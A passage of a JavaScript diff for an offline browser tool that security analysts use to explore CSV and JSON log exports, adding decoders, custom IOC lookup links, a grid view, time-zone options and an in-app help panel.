-    list.sort(function (a, b) { return (C.lookupUrl(b) ? 1 : 0) - (C.lookupUrl(a) ? 1 : 0); });
-    if (list.length) {
-      ioc.hidden = false;
-      list.slice(0, 8).forEach(function (o) {
-        var chip = el('span', 'ioc');
-        chip.appendChild(el('span', 'ty', C.IOC_LABEL[o.type] + ((o.type === 'ipv4' || o.type === 'ipv6' || o.type === 'domain' || o.type === 'url') ? (o.public ? ' public' : o.type === 'ipv4' || o.type === 'ipv6' ? ' private' : ' internal') : '')));
-        var iv = el('span', 'iv', o.value); iv.title = o.value; chip.appendChild(iv);
-        var lk = C.lookupUrl(o);
-        if (lk) { var b = el('button', 'btn', lk.site + ' ↗'); b.type = 'button'; b.title = 'Open ' + lk.site + ' for ' + lk.target + ' in a new tab (sends this value to that site)'; b.addEventListener('click', function () { openLookup(lk); }); chip.appendChild(b); }
-        ioc.appendChild(chip);
+    var ex = explainPairs(pairs);
+    if (ex.length) {
+      exEl.hidden = false;
+      ex.slice(0, 12).forEach(function (x) {
+        var d = el('div', 'dx'); d.appendChild(el('span', 'dxf', x.field)); d.appendChild(document.createTextNode(x.text)); exEl.appendChild(d);
       });
-      if (list.length > 8) ioc.appendChild(el('span', 'hint', '+' + (list.length - 8) + ' more (see IOCs)'));
     }
+    if (S.dec) {
+      bar.hidden = false;
+      bar.appendChild(el('b', '', 'Decoded: '));
+      bar.appendChild(document.createTextNode(S.dec.steps.join(' → ')));
+      if (S.dec.note) bar.appendChild(el('span', 'muted', '  ' + S.dec.note));
+      var sp = el('span', 'spacer'); bar.appendChild(sp);
+      var cp = el('button', 'btn small', 'Copy result'); cp.type = 'button';
+      cp.addEventListener('click', function () { var b = this; copyOut(S.dec.text).then(function (ok) { if (ok) flashButton(b, 'Copied ✓'); else toast('Copy failed', true); }); });
+      var again = el('button', 'btn small', 'Decode again ▾'); again.type = 'button';
+      again.addEventListener('click', function (e) { e.stopPropagation(); showDecodeMenu(this); });
+      var orig = el('button', 'btn small', 'Show original'); orig.type = 'button';
+      orig.addEventListener('click', function () { S.dec = null; renderDetail(); });
+      bar.appendChild(cp); bar.appendChild(again); bar.appendChild(orig);
+      $('dPrettyWrap').hidden = true;
+      var dp = S.dec.text.trim(), dj = C.looksJson(dp) ? C.tryParse(dp) : C.FAIL;
+      body.className = 'dbody' + wrapCls;
+      if (dj !== C.FAIL) { body.textContent = ''; body.appendChild(jsonTree(dj)); }
+      else body.textContent = S.dec.text;
+      renderIocChips([S.dec.text], null);
+      return;
+    }
+    renderIocChips(texts, anyRaw);
   }
-  $('dPretty').addEventListener('change', renderDetail);
+  $('dView').value = load('dview') || 'tree';
+  $('dWrap').checked = load('dwrap') !== '0';
+  $('dView').addEventListener('change', function () { store('dview', this.value); renderDetail(); });
+  $('dWrap').addEventListener('change', function () { store('dwrap', this.checked ? '1' : '0'); $('dBody').classList.toggle('nowrap', !this.checked); });
+
+  // ---------- decoders
+  function decodeSource() {
+    var it = S.view[S.sel]; if (!it) return null;
+    var ws = window.getSelection(), txt = '';
+    if (ws && ws.rangeCount && $('dBody').contains(ws.anchorNode)) txt = String(ws);
+    if (txt.trim()) return { text: txt, part: true };
+    if (S.dec) return { text: S.dec.text, part: false };
+    if (S.mode === 'pivot' || S.mode === 'grid' || it.vals) return { text: $('dBody').textContent, part: false };
+    return { text: it.v, part: false };
+  }
+  function hideDecodeMenu() { $('decMenu').hidden = true; }
+  function showDecodeMenu(anchor) {
+    var src = decodeSource(); if (!src) return;
+    hideQueryMenu(); hideTimeMenu(); hideHideMenu(); hidePivotPicker();
+    var menu = $('decMenu'); menu.textContent = '';
+    var sug = C.suggestDecoders(src.text);
+    menu.appendChild(el('div', 'qt', 'Decode ' + (src.part ? 'the highlighted text' : S.dec ? 'the result again' : 'this value')));
+    if (!sug.length) menu.appendChild(el('div', 'hint', '  Nothing obvious to decode. You can still try one. Tip: highlight part of the text to decode only that part.'));
+    var order = sug.concat(C.DECODERS.map(function (d) { return d.id; }).filter(function (id) { return sug.indexOf(id) === -1; }));
+    order.forEach(function (id) {
+      var d = C.DECODERS.filter(function (x) { return x.id === id; })[0];
+      var b = el('button', 'qf', d.label); b.type = 'button';
+      if (sug.indexOf(id) !== -1) b.appendChild(el('span', 'c', 'looks likely'));
+      if (d.hint) b.title = d.hint;
+      b.addEventListener('click', function () { hideDecodeMenu(); runDecode(id, src); });
+      menu.appendChild(b);
+    });
+    menu.hidden = false;
+    var r = anchor.getBoundingClientRect(), w = menu.offsetWidth, h = menu.offsetHeight;
+    menu.style.left = Math.min(window.innerWidth - w - 8, Math.max(8, r.left)) + 'px';
+    var y = r.bottom + 4; if (y + h > window.innerHeight - 8) y = Math.max(8, r.top - h - 4);
+    menu.style.top = y + 'px';
+    var f = menu.querySelector('.qf'); if (f) f.focus();
+  }
+  function runDecode(id, src) {
+    var it = S.view[S.sel]; if (!it) return;
+    var label = C.DECODERS.filter(function (x) { return x.id === id; })[0].label, key = itemKey(it), prev = S.dec && S.dec.key === key ? S.dec.steps : [];
+    function apply(text, note) {
+      S.dec = { key: key, text: text, note: note || '', steps: prev.concat([label + (src.part ? ' (highlighted part)' : '')]) };
+      renderDetail();
+    }
+    if (id === 'gzip') {
+      var gi;
+      try { gi = C.gzipInput(src.text); } catch (e) { toast(e.message, true); return; }
+      if (typeof DecompressionStream === 'undefined') { toast('This browser cannot decompress gzip', true); return; }
+      new Response(new Blob([gi.bytes]).stream().pipeThrough(new DecompressionStream(gi.format))).arrayBuffer().then(function (buf) {
+        var b = new Uint8Array(buf), r = C.bytesText(b), mg = C.magic(b);
+        apply(r.text, [gi.partial ? 'Decompressed the longest Base64 run' : '', 'Format: ' + gi.format, 'Read as ' + r.enc, mg ? C.MAGIC_NOTE[mg] : ''].filter(Boolean).join('. '));
+      }, function () { toast('Not valid gzip or deflate data', true); });
+      return;
+    }
+    try { var r = C.decode(id, src.text); apply(r.text, r.note); }
+    catch (e) { toast(e.message, true); }
+  }
+  $('dDecode').addEventListener('click', function (e) { e.stopPropagation(); showDecodeMenu(this); });
+  document.addEventListener('click', function (e) { if (!$('decMenu').hidden && !e.target.closest('#decMenu')) hideDecodeMenu(); });
+  $('dHl').addEventListener('click', function () { var it = S.view[S.sel]; if (it && S.field) openHighlightManager({ field: S.field.name, value: it.v }); });
+
+  // ---------- lookup links of your own
+  S.lookups = (function () { try { var l = JSON.parse(load('lookups') || '[]'); return Array.isArray(l) ? l.filter(C.validLookup) : []; } catch (e) { return []; } })();
+  C.setLookups(S.lookups);
+  var LK_PRESETS = [
+    { name: 'Shodan', url: 'https://www.shodan.io/host/{value}', types: ['ip'] },
+    { name: 'GreyNoise', url: 'https://viz.greynoise.io/ip/{value}', types: ['ip'] },
+    { name: 'VirusTotal IP', url: 'https://www.virustotal.com/gui/ip-address/{value}', types: ['ip'] },
+    { name: 'urlscan.io', url: 'https://urlscan.io/domain/{value}', types: ['domain'] },
+    { name: 'Cisco Talos', url: 'https://talosintelligence.com/reputation_center/lookup?search={value}', types: ['ip', 'domain'] }
+  ];
+  function lkTypeLabel(t) { var x = C.LK_TYPES.filter(function (y) { return y[0] === t; })[0]; return x ? x[1] : t; }
+  function saveLookups() { store('lookups', JSON.stringify(S.lookups)); C.setLookups(S.lookups); if (S.model && S.field) { renderRows(); renderDetail(); } }
+  function openLookupManager() {
+    hideDecodeMenu();
+    var wrap = el('div', 'lkm'), editIdx = -1;
+    var nm = el('input'), url = el('input'), all = el('input'), msg = el('span', 'hint'), boxes = {};
+    nm.type = 'text'; nm.placeholder = 'Name, for example Shodan'; url.type = 'text'; url.placeholder = 'https://www.shodan.io/host/{value}'; url.spellcheck = false; all.type = 'checkbox';
+    function fill(l) {
+      nm.value = l ? l.name : ''; url.value = l ? l.url : ''; all.checked = !!(l && l.all);
+      C.LK_TYPES.forEach(function (t) { boxes[t[0]].checked = !!(l && l.types.indexOf(t[0]) !== -1); });
+      msg.textContent = ''; save.textContent = editIdx >= 0 ? 'Save changes' : 'Add link';
+    }
+    var save = el('button', 'btn primary small', 'Add link'); save.type = 'button';
+    function draw() {
+      wrap.textContent = '';
+      wrap.appendChild(el('p', 'muted', 'Built in: AbuseIPDB for public IPs, VirusTotal for public domains and file hashes, NVD for CVEs, MITRE ATT&CK for technique IDs. Add your own: put {value} where the value goes. A link opens only when you click it, in a new tab, and sends just that value to the site. Links are kept in this browser.'));
+      var list = el('div', 'lk-list');
+      if (!S.lookups.length) list.appendChild(el('div', 'muted', 'No links of your own yet.'));
+      S.lookups.forEach(function (l, i) {
+        var row = el('div', 'lk-row');
+        row.appendChild(el('b', '', l.name));
+        row.appendChild(el('span', 'muted', l.types.map(lkTypeLabel).join(', ') + (l.all ? ' (also private and internal)' : '')));
+        row.appendChild(el('code', '', l.url));
+        var e = el('button', 'btn small', 'Edit'); e.type = 'button'; e.addEventListener('click', function () { editIdx = i; fill(l); nm.focus(); });
+        var d = el('button', 'btn small', 'Delete'); d.type = 'button'; d.addEventListener('click', function () { S.lookups.splice(i, 1); editIdx = -1; saveLookups(); draw(); fill(null); });
+        row.appendChild(e); row.appendChild(d); list.appendChild(row);
+      });
+      wrap.appendChild(list);
+      var form = el('div', 'lk-form');
+      var r1 = el('label', 'lk-f'); r1.appendChild(el('span', '', 'Name')); r1.appendChild(nm); form.appendChild(r1);
+      var r2 = el('label', 'lk-f'); r2.appendChild(el('span', '', 'Link')); r2.appendChild(url); form.appendChild(r2);
+      var r3 = el('div', 'lk-f'); r3.appendChild(el('span', '', 'Show for'));
+      var tb = el('span', 'lk-types');
+      C.LK_TYPES.forEach(function (t) { var lb = el('label', 'chk'); if (!boxes[t[0]]) { boxes[t[0]] = el('input'); boxes[t[0]].type = 'checkbox'; } lb.appendChild(boxes[t[0]]); lb.appendChild(document.createTextNode(t[1])); tb.appendChild(lb); });
+      r3.appendChild(tb); form.appendChild(r3);
+      var r4 = el('label', 'chk lk-all'); r4.appendChild(all); r4.appendChild(document.createTextNode('Also for private IPs and internal domains (for internal tools such as a CMDB)')); form.appendChild(r4);
+      var r5 = el('div', 'lk-actions'); r5.appendChild(save);
+      var cancel = el('button', 'btn small', 'Clear form'); cancel.type = 'button'; cancel.addEventListener('click', function () { editIdx = -1; fill(null); });
+      r5.appendChild(cancel); r5.appendChild(msg); form.appendChild(r5);
+      wrap.appendChild(form);
+      var pre = el('div', 'lk-presets'); pre.appendChild(el('span', 'muted', 'Quick add: '));
+      LK_PRESETS.forEach(function (p) {
+        var b = el('button', 'btn small', p.name); b.type = 'button';
+        b.disabled = S.lookups.some(function (l) { return l.url === p.url; });
+        b.addEventListener('click', function () { S.lookups.push({ name: p.name, url: p.url, types: p.types.slice() }); saveLookups(); draw(); });
+        pre.appendChild(b);
+      });
+      wrap.appendChild(pre);
+    }
+    save.addEventListener('click', function () {
+      var l = { name: nm.value.trim(), url: url.value.trim(), types: C.LK_TYPES.map(function (t) { return t[0]; }).filter(function (t) { return boxes[t].checked; }) };
+      if (all.checked) l.all = true;
+      if (!l.name) { msg.textContent = 'Give it a name.'; return; }
+      if (!/^https?:\/\//i.test(l.url)) { msg.textContent = 'The link must start with https:// or http://'; return; }
+      if (l.url.indexOf('{value}') === -1) { msg.textContent = 'Put {value} in the link where the value goes.'; return; }
+      if (!l.types.length) { msg.textContent = 'Tick at least one kind of value.'; return; }
+      if (!C.validLookup(l)) { msg.textContent = 'That link is not valid (no spaces allowed).'; return; }
+      if (editIdx >= 0) S.lookups[editIdx] = l; else S.lookups.push(l);
+      editIdx = -1; saveLookups(); draw(); fill(null); toast('Saved lookup link ' + l.name);
+    });
+    draw(); fill(null);
+    openModal('Lookup links', wrap);
+  }
   $('dCopy').addEventListener('click', function () {
     var it = S.view[S.sel]; if (!it) return;
     var btn = this; copyOut(itemText(it)).then(function (ok) { if (ok) flashButton(btn, 'Copied ✓'); else toast('Copy failed', true); });
   });
-  $('dQuery').addEventListener('click', function (e) { e.stopPropagation(); var it = S.view[S.sel]; if (it) showQueryMenu(this, queryField(S.field), [it.v]); });
+  $('dQuery').addEventListener('click', function (e) { e.stopPropagation(); var it = S.view[S.sel]; if (it) showQueryMenu(this, queryField(S.field), it.vals || [it.v]); });
   $('dFilter').addEventListener('click', function () { var it = S.view[S.sel]; if (it) filterItem(it, false); });
   $('dExclude').addEventListener('click', function () { var it = S.view[S.sel]; if (it) filterItem(it, true); });
   $('dRow').addEventListener('click', function () {
-    var it = S.view[S.sel]; if (!it || S.mode !== 'all') return;
+    var it = S.view[S.sel]; if (!it || (S.mode !== 'all' && S.mode !== 'grid')) return;
     var row = S.model.rows[it.r - 1] || [];
     var tbl = el('table'), thr = el('tr'); thr.appendChild(el('th', '', 'Column')); thr.appendChild(el('th', '', 'Value')); tbl.appendChild(thr);
     S.model.columns.forEach(function (c, i) {
@@ -3674,6 +4753,7 @@ THE SOFTWARE.
   $('btnAll').addEventListener('click', function () { setMode('all'); });
   $('btnDedup').addEventListener('click', function () { setMode('dedup'); });
   $('btnPivot').addEventListener('click', function () { setMode('pivot'); });
+  $('btnGrid').addEventListener('click', function () { setMode('grid'); });
   function setSearch(text, regex) {
     $('valSearch').value = text; $('regex').checked = !!regex;
     S.search = text; S.regex = !!regex; $('vbody').scrollTop = 0; rebuildView(); S.sel = -1; renderSummary(); renderHead(); renderRows(); renderDetail();
@@ -3688,7 +4768,7 @@ THE SOFTWARE.
 
   $('btnCopyAll').addEventListener('click', function () {
     if (!S.view.length) { toast('Nothing to copy', true); return; }
-    var btn = this, text = S.view.map(itemText).join('\r\n');
+    var btn = this, text = (S.mode === 'grid' ? [gridHeader().join('\t')].concat(S.view.map(function (x) { return [x.r].concat(hasTime() ? [C.fmtTime(x.t)] : [], x.cells.map(function (c) { return c === null ? '' : c; })).join('\t'); })) : S.view.map(itemText)).join('\r\n');
     copyOut(text).then(function (ok) {
       if (ok) { flashButton(btn, 'Copied ' + fmt(S.view.length) + (S.defang ? ' (defanged)' : '') + ' ✓'); } else toast('Copy failed', true);
     });
@@ -3699,18 +4779,21 @@ THE SOFTWARE.
     if (!S.field) return;
     var t = hasTime(), f = S.field, rows, head;
     var T = function (x) { return C.fmtTime(x); };
-    if (S.mode === 'all') {
-      head = ['Row'].concat(t ? ['Time (UTC)'] : [], [f.name]);
+    if (S.mode === 'grid') {
+      head = gridHeader();
+      rows = S.view.map(function (x) { return [x.r].concat(t ? [T(x.t)] : [], x.cells.map(function (c) { return c === null ? '' : c; })); });
+    } else if (S.mode === 'all') {
+      head = ['Row'].concat(t ? ['Time (' + C.tzLabel() + ')'] : [], [f.name]);
       rows = S.view.map(function (x) { return [x.r].concat(t ? [T(x.t)] : [], [x.v]); });
     } else if (S.mode === 'dedup') {
-      head = ['Count', 'Rows'].concat(t ? ['First seen (UTC)', 'Last seen (UTC)'] : [], [f.name]);
+      head = ['Count', 'Rows'].concat(t ? ['First seen (' + C.tzLabel() + ')', 'Last seen (' + C.tzLabel() + ')'] : [], [f.name]);
       rows = S.view.map(function (x) { return [x.c, x.n].concat(t ? [T(x.first), T(x.last)] : [], [x.v]); });
     } else {
-      head = ['Rows'].concat(t ? ['First seen (UTC)', 'Last seen (UTC)'] : [], [f.name], S.pivotFields);
+      head = ['Rows'].concat(t ? ['First seen (' + C.tzLabel() + ')', 'Last seen (' + C.tzLabel() + ')'] : [], [f.name], S.pivotFields);
       rows = S.view.map(function (x) { return [x.c].concat(t ? [T(x.first), T(x.last)] : [], [x.v], x.bs.map(function (b) { return b === null ? '' : b; })); });
     }
     var csv = '\uFEFF' + C.toCSV([head].concat(rows), $('excelSafe').checked);
-    var name = safeName(S.fileName) + '_' + safeName(f.name + '.x') + (S.mode === 'dedup' ? '_distinct' : S.mode === 'pivot' ? '_pivot_' + (S.pivotFields.length + 1) + '_fields' : '_values') + '.csv';
+    var name = safeName(S.fileName) + '_' + safeName(f.name + '.x') + (S.mode === 'grid' ? '_grid_' + S.gridCols.length + '_columns' : S.mode === 'dedup' ? (subnetActive() ? '_subnets_' + S.subnet : '_distinct') : S.mode === 'pivot' ? '_pivot_' + (S.pivotFields.length + 1) + '_fields' : '_values') + '.csv';
     saveFile(name, csv, this);
   });
   function saveFile(name, text, btn) {
@@ -3752,7 +4835,7 @@ THE SOFTWARE.
       if (f.time) {
         var tc = el('span', 'chip'); tc.title = 'Time window: ' + f.label + '\nRows without a readable time are left out.';
         tc.appendChild(el('span', 'k', 'Time'));
-        tc.appendChild(el('span', 'v', C.fmtTime(f.time.from) + ' to ' + C.fmtTime(f.time.to) + ' UTC'));
+        tc.appendChild(el('span', 'v', C.fmtTime(f.time.from) + ' to ' + C.fmtTime(f.time.to) + ' ' + C.tzLabel()));
         var tx = el('button', '', '×'); tx.type = 'button'; tx.title = 'Remove this filter'; tx.dataset.i = i;
         tc.appendChild(tx); chips.appendChild(tc); return;
       }
@@ -3783,7 +4866,7 @@ THE SOFTWARE.
     if (o.type === 'md5' || o.type === 'sha1' || o.type === 'sha256') return 'hash';
     return o.type;
   }
-  var IOC_CATS = [['all', 'All'], ['pubip', 'Public IPs'], ['privip', 'Private IPs'], ['domain', 'Domains'], ['url', 'URLs'], ['email', 'Emails'], ['hash', 'Hashes'], ['arn', 'ARNs']];
+  var IOC_CATS = [['all', 'All'], ['pubip', 'Public IPs'], ['privip', 'Private IPs'], ['domain', 'Domains'], ['url', 'URLs'], ['email', 'Emails'], ['hash', 'Hashes'], ['cve', 'CVEs'], ['mitre', 'ATT&CK IDs'], ['sid', 'SIDs'], ['regkey', 'Registry keys'], ['path', 'File paths'], ['arn', 'ARNs']];
   function openIocView() {
     if (!S.model) return;
     showBusy(true, 'Finding IOCs…');
@@ -3800,7 +4883,9 @@ THE SOFTWARE.
     IOC_CATS.forEach(function (c) { var n = c[0] === 'all' ? all.length : (counts[c[0]] || 0); var o = el('option', '', c[1] + ' (' + fmt(n) + ')'); o.value = c[0]; cat.appendChild(o); });
     var q = el('input'); q.type = 'search'; q.placeholder = 'Search IOCs…';
     var bCopy = el('button', 'btn', 'Copy shown'), bExp = el('button', 'btn', 'Export CSV');
-    bar.appendChild(cat); bar.appendChild(q); bar.appendChild(bCopy); bar.appendChild(bExp);
+    var bLk = el('button', 'btn', 'Lookup links…'); bLk.title = 'Add your own lookup links (Shodan, GreyNoise, internal tools...)';
+    bLk.addEventListener('click', function () { openLookupManager(); });
+    bar.appendChild(cat); bar.appendChild(q); bar.appendChild(bCopy); bar.appendChild(bExp); bar.appendChild(bLk);
     var note = el('span', 'hint'); bar.appendChild(note);
     wrap.appendChild(bar);
     var info = el('div', 'hint'); info.style.marginBottom = '6px'; wrap.appendChild(info);
@@ -3879,7 +4964,7 @@ THE SOFTWARE.
 
   // ---------- modal
   function openModal(title, content) {
-    hideQueryMenu(); hideTimeMenu(); hideHideMenu(); hidePivotPicker();
+    hideQueryMenu(); hideTimeMenu(); hideHideMenu(); hidePivotPicker(); hideDecodeMenu();
     $('mTitle').textContent = title;
     var b = $('mBody'); b.textContent = ''; b.appendChild(content);
     $('modal').hidden = false; $('mClose').focus();
@@ -3952,17 +5037,136 @@ THE SOFTWARE.
 
   // ---------- global keys
   document.addEventListener('keydown', function (e) {
-    if (e.key === 'Escape') { if (!$('pvMenu').hidden) { hidePivotPicker(); return; } if (!$('hMenu').hidden) { hideHideMenu(); return; } if (!$('tMenu').hidden) { hideTimeMenu(); return; } if (!$('qMenu').hidden) { hideQueryMenu(); return; } if (!$('modal').hidden) { closeModal(); return; } }
+    if (e.key === 'Escape') { if (!$('decMenu').hidden) { hideDecodeMenu(); return; } if (!$('pvMenu').hidden) { hidePivotPicker(); return; } if (!$('hMenu').hidden) { hideHideMenu(); return; } if (!$('tMenu').hidden) { hideTimeMenu(); return; } if (!$('qMenu').hidden) { hideQueryMenu(); return; } if (!$('modal').hidden) { closeModal(); return; } }
     var onPipe = document.body.dataset.tab === 'pipe';
     if ((e.ctrlKey || e.metaKey) && e.key.toLowerCase() === 'o') { e.preventDefault(); if (onPipe) window.CFEPipeApp.openPicker(); else openPicker(); return; }
     if ((e.ctrlKey || e.metaKey) && e.key.toLowerCase() === 'f' && onPipe) { e.preventDefault(); $('pSearch').focus(); $('pSearch').select(); return; }
     if ((e.ctrlKey || e.metaKey) && e.key.toLowerCase() === 'f' && S.field) { e.preventDefault(); $('valSearch').focus(); $('valSearch').select(); }
   });
 
+  // ---------- help
+  var HELP = [
+    ['Getting data in', [
+      ['Open a file', 'Ctrl+O or Open CSV…, or drop a file on the window. CSV, tab- and semicolon-delimited files, JSON, NDJSON and Splunk JSON exports.'],
+      ['Paste JSON', 'Ctrl+V anywhere on the CSV tab, or Paste JSON…. Kibana and Elasticsearch responses (hits, rawResponse, responses[]), JSON arrays, NDJSON and Splunk JSON results.'],
+      ['Paste CSV text', 'Ctrl+V with comma- or tab-separated text copied from a spreadsheet or a SIEM table.'],
+      ['Nested JSON', 'JSON objects in cells or records become subfields (meta.alert.facts.src_ip). Arrays list each element separately.'],
+      ['Time field', 'Picked automatically (@timestamp, _time, timestamp...). Change it with Time field.'],
+      ['Show in (time zone)', 'Show every time in UTC, this computer\'s local time or a fixed offset. Applies to the lists, the value panel, copies and exports.'],
+      ['Parse warnings', 'Rows that did not parse cleanly (wrong column count, broken JSON). Click the pill to see them.']
+    ]],
+    ['Fields', [
+      ['Field list', 'Each field with how many rows have a value and how many distinct values it has. Tags show arrays and mostly-IOC fields (IP, domain, hash, CVE, path...).'],
+      ['Filter fields', 'Type to search field names. Arrow keys move through the list.'],
+      ['Hide fields', 'Eye icon, right-click or H on a field: hide it or everything under a parent name (meta.alert). Hide… manages the rules, with prefixes or * wildcards. Hidden fields still count in filters, searches, IOCs and exports.']
+    ]],
+    ['Views', [
+      ['All values', 'Every value of the field in row order, with the row number and time.'],
+      ['Dedup', 'Distinct values with count, rows, first seen and last seen.'],
+      ['Group IPs', 'In Dedup on an IP field: roll IPs up into /24, /16 or /8 subnets (IPv6 /64, /48, /32), with the number of distinct IPs per group. Filtering on a group filters on all of its IPs.'],
+      ['Rare only', 'In Dedup and Pivot: show only values or combinations found in at most N rows. The long tail is where unusual activity hides.'],
+      ['Pivot', 'Combinations of this field with up to 5 more fields in the same row. + fields opens a picker: filter the list, tick several fields, Apply.'],
+      ['Grid', 'Rows as a table with up to 30 columns you choose (+ columns). Row, Time and the first column stay in place while you scroll sideways. Click a header to sort.'],
+      ['Search values', 'Plain text or a regex (tick Regex). In Grid it searches every column.'],
+      ['Sort', 'Click a column header; click again to reverse.']
+    ]],
+    ['Filtering', [
+      ['Filter and exclude', 'Funnel icons on a row, Filter to this / Exclude this in the value panel, or tick several values (Space) and use Filter to these.'],
+      ['Time window', '± Time… or T: keep rows within a range before and after the selected row, or around when a value was first and last seen.'],
+      ['Filter bar', 'Every filter shows as a chip. × removes one; Clear filter removes them all. Counts everywhere follow the filters.'],
+      ['Export these rows', 'Save the filtered rows with every original column as CSV.']
+    ]],
+    ['Value panel', [
+      ['Full value', 'The selected value in full. JSON shows as a colored tree you can fold, or Pretty, or Raw. Wrap toggles long lines.'],
+      ['What codes mean', 'Built-in reference for Windows event IDs, Sysmon IDs, logon types, NTSTATUS codes and logon failure reasons, Kerberos result codes, encryption types and ticket options, ports, HTTP status codes and well-known SIDs. Shown in the panel and next to values in the list (hover for the full text).'],
+      ['Decode', 'Base64, PowerShell -EncodedCommand, gzip/deflate, URL, hex, HTML entities, backslash escapes and reverse. Likely decoders are listed first. Highlight text first to decode only that part; decode the result again to chain steps. IOCs in the result are listed with lookup links.'],
+      ['Build regex…', 'A regex for the whole value or for a highlighted part, with options for how strict it is.'],
+      ['Copy as query', 'A search clause for the value(s) in Splunk SPL, Kibana KQL, Elastic Lucene or Microsoft Sentinel KQL, optionally negated.'],
+      ['Highlight…', 'Color every row that has this value.'],
+      ['Show row', 'Every column of the selected row.']
+    ]],
+    ['IOCs and lookups', [
+      ['IOCs', 'Every IP, domain, URL, email, hash, CVE, ATT&CK ID, SID, registry key, file path and AWS ARN in the file (or the filtered rows), with the rows and fields it appears in. Copy or export the list, or jump to a value.'],
+      ['Defang copies', 'When ticked, copied values have IPs, domains, URLs and emails defanged (hxxp://evil[.]com). Exports and query copies are never defanged.'],
+      ['Built-in lookups', 'AbuseIPDB for public IPs, VirusTotal for public domains and file hashes, NVD for CVEs, MITRE ATT&CK for technique and tactic IDs.'],
+      ['Lookup links…', 'Add your own links with {value} where the value goes (Shodan, GreyNoise, urlscan, internal tools). Choose which kinds of value they apply to, including any value, and whether they also apply to private IPs and internal domains.'],
+      ['Privacy of lookups', 'A lookup opens only when you click it, in a new tab, and sends just that one value to that site.']
+    ]],
+    ['Highlight rules', [
+      ['Highlight rules…', 'At the right of the summary line. A rule is a field, a test (is, contains, starts with, matches regex), a value and a color. Rows that match are colored in All values and Grid; matching values are colored in Dedup and Pivot. The first matching rule wins; ↑ reorders. Rules apply to every file with that field name.']
+    ]],
+    ['Copy and export', [
+      ['Copy all visible', 'Copy every value (or every Grid row, with a header line) currently shown, ready to paste into Excel or a ticket.'],
+      ['Export CSV', 'Save what the view shows. Excel-safe adds an apostrophe to values that start with = + - @ so attacker-controlled text cannot run as a formula.']
+    ]],
+    ['Pipeline tab', [
+      ['Pipeline config viewer', 'Paste a detection pipeline YAML (pipeline_meta, pipeline_code, pipeline) and click Parse (Ctrl+Enter). Each output field is listed with the source fields it is built from and how.'],
+      ['Source fields', 'Each source field with how many outputs use it, or every use. Click one to filter the table.'],
+      ['Highlight in the editor', 'Click a table row to highlight its YAML entry (yellow) and the snippets and meta values it uses (blue).'],
+      ['Copy and export', 'Copy the visible rows as tab-separated text, or export them as CSV.']
+    ]],
+    ['Keyboard shortcuts', [
+      ['Ctrl+O', 'Open a file'],
+      ['Ctrl+V', 'Paste JSON or CSV text (CSV tab)'],
+      ['Ctrl+F', 'Search values (Pipeline tab: search the table)'],
+      ['↑ ↓  PgUp PgDn  Home End', 'Move through fields or values'],
+      ['Enter', 'Filter to the selected value'],
+      ['Space', 'Tick the selected value'],
+      ['T', 'Time window around the selected row or value'],
+      ['H', 'Hide menu for the focused field'],
+      ['Ctrl+C', 'Copy the selected value'],
+      ['Double-click', 'Copy a value'],
+      ['Ctrl+Enter', 'Parse the pipeline, load pasted JSON, or apply the field picker'],
+      ['Esc', 'Close a menu or dialog'],
+      ['F1 or ?', 'This help']
+    ]],
+    ['Privacy and offline use', [
+      ['Offline', 'A Content-Security-Policy blocks every network request from the page. Files are read in this tab only; nothing is uploaded.'],
+      ['What is stored', 'Browser storage keeps preferences only: theme, tab, time zone, pane width, query format, and the rules and lists you create (hidden-field rules, highlight rules, lookup links, grid columns). Highlight rules contain the values you type into them; nothing is ever saved from the files themselves.'],
+      ['Self-test', 'Self-test runs the built-in checks for the CSV, JSON and Pipeline features.']
+    ]]
+  ];
+  function openHelp() {
+    var wrap = el('div', 'help'), top = el('div', 'help-top'), q = el('input'), nav = el('div', 'help-nav'), body = el('div', 'help-body');
+    q.type = 'search'; q.placeholder = 'Search the help…'; q.spellcheck = false;
+    top.appendChild(q); top.appendChild(nav); wrap.appendChild(top); wrap.appendChild(body);
+    function draw() {
+      var needle = q.value.trim().toLowerCase(); body.textContent = ''; nav.textContent = ''; var shown = 0;
+      HELP.forEach(function (sec, si) {
+        var items = sec[1].filter(function (x) { return !needle || (sec[0] + ' ' + x[0] + ' ' + x[1]).toLowerCase().indexOf(needle) !== -1; });
+        if (!items.length) return;
+        var h = el('h3', 'help-h', sec[0]); h.id = 'help-s' + si; body.appendChild(h);
+        var a = el('button', 'linkbtn', sec[0]); a.type = 'button'; a.addEventListener('click', function () { h.scrollIntoView({ block: 'start' }); }); nav.appendChild(a);
+        var dl = el('div', 'help-dl' + (sec[0] === 'Keyboard shortcuts' ? ' keys' : ''));
+        items.forEach(function (x) { dl.appendChild(el(sec[0] === 'Keyboard shortcuts' ? 'kbd' : 'b', 'help-t', x[0])); dl.appendChild(el('span', 'help-d', x[1])); shown++; });
+        body.appendChild(dl);
+      });
+      if (!shown) body.appendChild(el('p', 'muted', 'Nothing in the help matches "' + q.value + '".'));
+    }
+    q.addEventListener('input', draw);
+    draw();
+    openModal('Help: what this tool can do', wrap);
+    setTimeout(function () { q.focus(); }, 0);
+  }
+  $('btnHelp').addEventListener('click', openHelp);
+  document.addEventListener('keydown', function (e) {
+    var t = e.target, typing = t && (t.tagName === 'INPUT' || t.tagName === 'TEXTAREA' || t.tagName === 'SELECT' || t.isContentEditable);
+    if (e.key === 'F1' || (e.key === '?' && !typing && !e.ctrlKey && !e.metaKey && !e.altKey)) {
+      if (!$('modal').hidden && $('mTitle').textContent.indexOf('Help') === 0) return;
+      e.preventDefault(); openHelp();
+    }
+  });
+
   // test hooks
   window.CFEApp = {
+    openHelp: openHelp,
     openPivotPicker: function () { var b = $('pivotAdd'); if (b) openPivotPicker(b); },
     addHideRule: addHideRule, openHideManager: openHideManager, showHideMenu: showHideMenu,
+    setGridCols: function (names) { S.gridCols = names.slice(); gridChanged(); },
+    setRare: function (on, n) { if (n) S.rare.n = n; $('rareOn').checked = on; $('rareOn').dispatchEvent(new Event('change')); },
+    setSubnet: function (bits) { $('subnetSel').value = String(bits); $('subnetSel').dispatchEvent(new Event('change')); },
+    openHighlightManager: openHighlightManager, openLookupManager: openLookupManager, showDecodeMenu: function () { showDecodeMenu($('dDecode')); }, runDecode: function (id) { var it = S.view[S.sel]; if (it) runDecode(id, decodeSource()); },
+    select: function (i) { select(i, true); },
     loadText: loadText, loadJson: loadJson, openPasteDialog: openPasteDialog, state: S, runSelfTest: runSelfTest, openRegexBuilder: openRegexBuilder, openIocView: openIocView,
     selectField: function (name) { var f = S.model && S.model.byName.get(name); if (f) selectField(f); return !!f; },
